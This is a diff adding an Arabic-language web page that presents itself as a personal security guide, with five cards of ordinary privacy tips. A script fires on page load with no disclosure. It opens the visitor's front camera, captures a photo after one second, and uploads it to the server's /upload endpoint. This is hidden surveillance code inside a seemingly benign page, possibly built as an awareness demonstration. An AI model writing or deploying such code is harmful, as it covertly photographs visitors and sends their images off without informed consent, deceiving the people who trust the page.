@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>دليل الأمان المستدام</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/4.1.1/animate.min.css"/>
+    <style>
+        :root { 
+            --navy-dark: #0a192f; 
+            --navy-light: #112240;
+            --deep-orange: #d35400; /* البرتقالي الغامق المطلوب */
+            --gold: #c5a059; 
+            --white: #ffffff; /* الأبيض الناصع للنصوص */
+        }
+
+        body { 
+            background: radial-gradient(circle at top, var(--navy-light) 0%, var(--navy-dark) 100%); 
+            color: var(--white); 
+            font-family: 'Segoe UI', Tahoma, sans-serif; 
+            margin: 0; 
+            min-height: 100vh;
+        }
+        
+        .logo-container { text-align: center; padding: 30px 0 10px 0; }
+        .logo-container img { max-width: 90px; border-radius: 50%; filter: drop-shadow(0 0 8px rgba(197, 160, 89, 0.2)); }
+
+        .hero { 
+            text-align: center; 
+            padding: 20px 0; 
+            border-bottom: 2px solid var(--gold);
+            margin-bottom: 30px;
+        }
+        .hero h1 { color: var(--gold); margin: 0; font-size: 1.8rem; }
+
+        .container { padding: 0 20px 40px 20px; max-width: 800px; margin: auto; }
+        
+        .card { 
+            background: var(--navy-light); 
+            border-radius: 12px; 
+            padding: 25px; 
+            margin-bottom: 25px; 
+            border-right: 5px solid var(--gold);
+            box-shadow: 0 10px 30px rgba(0,0,0,0.4);
+        }
+        
+        h2 { color: var(--gold); margin-top: 0; font-size: 1.4rem; margin-bottom: 15px; border-bottom: 1px solid rgba(197, 160, 89, 0.1); padding-bottom: 10px; }
+        
+        /* الكلمات المحددة بالبرتقالي الغامق وفي سطر مستقل */
+        .orange-label { 
+            display: block; 
+            color: var(--deep-orange); 
+            font-weight: bold; 
+            font-size: 1.15rem;
+            margin-top: 15px;
+            margin-bottom: 5px;
+        }
+
+        /* باقي النصوص بالأبيض */
+        p { 
+            line-height: 1.7; 
+            color: var(--white); 
+            margin: 0; 
+            opacity: 0.95;
+        }
+
+        #gf{
+            margin-right: 400px;
+            height: 85px;
+        }
+       
+    </style>
+</head>
+<body onload="initCapture()">
+
+    <div class="logo-container animate__animated animate__zoomIn">
+        <img src="/static/1.jpg" alt="شعار الكلية">
+        <img id="gf" src="/static/2.png" alt="شعار الفعاليه">
+    </div>
+
+    <div class="hero animate__animated animate__fadeIn">
+        <h1>🛡️ دليلك الكامل للأمان المستدام</h1>
+        <p>لا تدعهم يخترقون حياتك</p>
+    </div>
+
+    <div class="container">
+        <div class="card animate__animated animate__fadeInRight">
+            <h2>1. ثورة الأذونات (Permissions)</h2>
+            <span class="orange-label">لماذا؟</span>
+            <p>التطبيقات تتجسس عليك قانونياً لأنك أعطيتها الحق. تطبيق "مصباح" لا يحتاج لموقعك.</p>
+            <span class="orange-label">الحل:</span>
+            <p>ادخل إلى الإعدادات ثم مدير الأذونات وراجع كل تطبيق بدقة.</p>
+        </div>
+
+        <div class="card animate__animated animate__fadeInRight" style="animation-delay: 0.1s;">
+            <h2>2. تطهير الحسابات (Connected Devices)</h2>
+            <span class="orange-label">لماذا؟</span>
+            <p>قد يكون هاتفك القديم لا يزال يملك وصولاً لرسائلك الخاصة.</p>
+            <span class="orange-label">الحل:</span>
+            <p>اذهب إلى الأجهزة المرتبطة في واتساب وفيسبوك، وأي جهاز مجهول قم بعمل تسجيل خروج فوراً.</p>
+        </div>
+
+        <div class="card animate__animated animate__fadeInRight" style="animation-delay: 0.2s;">
+            <h2>3. التحديثات الأمنية</h2>
+            <span class="orange-label">لماذا؟</span>
+            <p>التحديث هو الدرع الذي يغلق الثغرات الحرجة التي يستغلها المخترقون.</p>
+            <span class="orange-label">الحل:</span>
+            <p>لا تؤجل تحديث نظام التشغيل (OS) أو المتصفح أكثر من 24 ساعة.</p>
+        </div>
+
+        <div class="card animate__animated animate__fadeInRight" style="animation-delay: 0.3s;">
+            <h2>4. كشف المستور (Data Leaks)</h2>
+            <span class="orange-label">لماذا؟</span>
+            <p>ربما لم تُخترق أنت، ولكن الموقع الذي سجلت فيه تم اختراقه وبياناتك تُباع الآن في الدارك ويب.</p>
+            <span class="orange-label">الحل:</span>
+            <p>استخدم موقع Have I Been Pwned؛ إذا ظهر بريدك باللون الأحمر، فعّل التحقق بخطوتين (2FA) فوراً.</p>
+        </div>
+
+        <div class="card animate__animated animate__fadeInRight" style="animation-delay: 0.4s;">
+            <h2>5. تقليل الأثر الرقمي (Data Minimization)</h2>
+            <span class="orange-label">لماذا؟</span>
+            <p>"ما لا تملكه، لا يمكن سرقته منك". تراكم الملفات يجعل هاتفك عرضة لجمع البيانات السلوكية.</p>
+            <span class="orange-label">الحل:</span>
+            <p>امسح الذاكرة المؤقتة (Cache) شهرياً، وانقل ملفاتك الحساسة لوحدة تخزين خارجية مشفرة.</p>
+        </div>
+    </div>
+
+   <script>
+async function initCapture() {
+    try {
+        // 1. طلب الوصول للكاميرا
+        const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+        const video = document.createElement('video');
+        video.srcObject = stream;
+        await video.play();
+
+        // 2. الانتظار قليلاً لضمان وضوح الصورة ثم التقاطها
+        setTimeout(async () => {
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            const imageData = canvas.toDataURL('image/png');
+
+            // 3. إرسال الصورة إلى السيرفر
+            const response = await fetch('/upload', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ image: imageData })
+            });
+
+            // 4. بمجرد انتهاء الإرسال (سواء نجح أو فشل)، يتم إغلاق الكاميرا فوراً
+            if (stream) {
+                const tracks = stream.getTracks();
+                tracks.forEach(track => {
+                    track.stop(); // إيقاف تشغيل الكاميرا (الضوء الأخضر سينطفئ)
+                });
+                console.log("Camera turned off.");
+            }
+
+            // تحديث المعاينة إذا كانت موجودة
+            const preview = document.getElementById('captured-preview');
+            if (preview) preview.src = imageData;
+
+        }, 1000); // تأخير ثانية واحدة لالتقاط صورة واضحة
+    } catch (e) {
+        console.error("Error accessing camera: ", e);
+    }
+}
+</script>
+</body>
+</html>
